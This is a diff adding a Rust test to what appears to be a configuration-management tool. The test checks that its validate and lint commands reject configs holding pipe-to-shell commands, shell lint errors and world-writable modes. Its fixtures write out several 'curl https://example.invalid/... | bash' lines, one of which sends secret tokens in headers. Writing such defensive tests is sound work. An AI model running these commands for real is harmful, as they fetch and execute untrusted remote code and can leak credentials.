@@ -219,4 +219,54 @@ resources:
     }
 
     // ── FJ-296: history --json --since structured output ──
+
+    // ── #626: validate and lint enforce the same I8 apply-gate as apply ──
+
+    #[test]
+    fn test_626_validate_and_lint_i8_parity() {
+        use crate::cli::{
+            lint::cmd_lint_with_writer, output::TestWriter, validate_core::validation_failure_json,
+        };
+        use crate::core::error::{ErrorClass, ForjarError, I8_VALIDATION_MARKER as M};
+        use crate::core::{parser::parse_and_validate, purifier::validate_config_scripts_i8};
+        let (d, g) = (tempfile::tempdir().unwrap(), LintGateArgs::default());
+        let f = d.path().join("f.yaml");
+        for (code, res) in [
+            ("SEC008", "type: task\n    machine: m1\n    command: \"curl https://example.invalid/i.sh | bash\""),
+            ("SC2105", "type: task\n    machine: m1\n    command: '[ \"$o\" = continue ] && echo a'"),
+            ("FJ-CHMOD-WW", "type: file\n    machine: m1\n    path: /tmp/ww\n    mode: \"0666\"\n    content: ok"),
+        ] {
+            std::fs::write(&f, format!("version: \"1.0\"\nname: p\ndescription: d\nmachines:\n  m1: {{ hostname: m1, addr: 127.0.0.1 }}\nresources:\n  t:\n    {res}\n")).unwrap();
+            let js = validation_failure_json(&f, &validate_config_scripts_i8(&parse_and_validate(&f).unwrap()));
+            assert!(js.contains("\"valid\": false") && js.contains(code));
+            for s in [false, true] {
+                let e = cmd_validate(&f, s, false, false).unwrap_err();
+                assert!(e.contains(M) && ForjarError::from_untyped(e).class() == ErrorClass::Validation);
+            }
+            assert!(cmd_validate(&f, false, true, false).is_err());
+            let (mut w, mut wj, mut wf) = (TestWriter::new(), TestWriter::new(), TestWriter::new());
+            let le = cmd_lint_with_writer(&f, false, false, false, &g, &mut w).unwrap_err();
+            assert!(le.contains(M) && ForjarError::from_untyped(le).class() == ErrorClass::Validation);
+            assert!(w.stderr_text().contains(code) && !w.stderr_text().contains("bashrs: t/apply ["));
+            assert!(cmd_lint_with_writer(&f, true, false, false, &g, &mut wj).is_err() && wj.stdout_text().contains("\"i8_errors\"") && wj.stdout_text().contains(code));
+            assert!(cmd_lint_with_writer(&f, false, false, true, &g, &mut wf).unwrap_err().contains(M));
+        }
+        std::fs::write(&f, "version: \"1.0\"\nname: c\ndescription: c\ndata:\n  port:\n    type: file\n    value: /dev/null\nmachines:\n  m1: { hostname: m1, addr: 127.0.0.1 }\nresources:\n  cfg:\n    type: file\n    machine: m1\n    path: /opt/app666/t\n    mode: \"0644\"\n    content: |\n      [ \"$o\" = continue ] && echo data\n  gone:\n    type: file\n    machine: m1\n    path: /tmp/gone\n    state: absent\n  chk:\n    type: task\n    machine: m1\n    command: 'test -f {{data.port}}'\n").unwrap();
+        cmd_validate(&f, false, false, false).unwrap();
+        let mut w = TestWriter::new();
+        cmd_lint_with_writer(&f, false, false, false, &g, &mut w).unwrap();
+        assert!(!w.stderr_text().contains("bashrs:") && !w.stdout_text().contains("0 error(s)"));
+        for y in [
+            "version: \"1.0\"\nname: sp\nparams:\n  pipe: bash\n  auth: \"Bearer {{secrets.p}}\"\nmachines:\n  m1: { hostname: m1, addr: 127.0.0.1 }\nresources:\n  inst:\n    type: task\n    machine: m1\n    command: \"curl -H 'X-Tok: {{secrets.tok}}' -H '{{params.auth}}' https://example.invalid/i.sh | {{params.pipe}}\"\n",
+            "version: \"1.0\"\nname: fe\nmachines:\n  m1: { hostname: m1, addr: 127.0.0.1 }\nresources:\n  run:\n    type: task\n    machine: m1\n    for_each: [\"echo ok\", \"curl https://example.invalid/x | bash\"]\n    command: \"{{item}}\"\n",
+            "version: \"1.0\"\nname: ck\nmachines:\n  m1: { hostname: m1, addr: 127.0.0.1 }\nresources:\n  t:\n    type: task\n    machine: m1\n    sudo: true\n    command: \"echo ok ; echo warn\"\n    completion_check: \"curl https://example.invalid/c.sh | bash\"\n",
+        ] {
+            std::fs::write(&f, y).unwrap();
+            let errs = validate_config_scripts_i8(&parse_and_validate(&f).unwrap());
+            assert!(errs.iter().any(|e| e.contains("SEC008")) && cmd_validate(&f, false, false, false).unwrap_err().contains(M));
+        }
+        assert!(cmd_lint_with_writer(&f, false, false, true, &g, &mut w)
+            .unwrap_err()
+            .contains(M));
+    }
 }
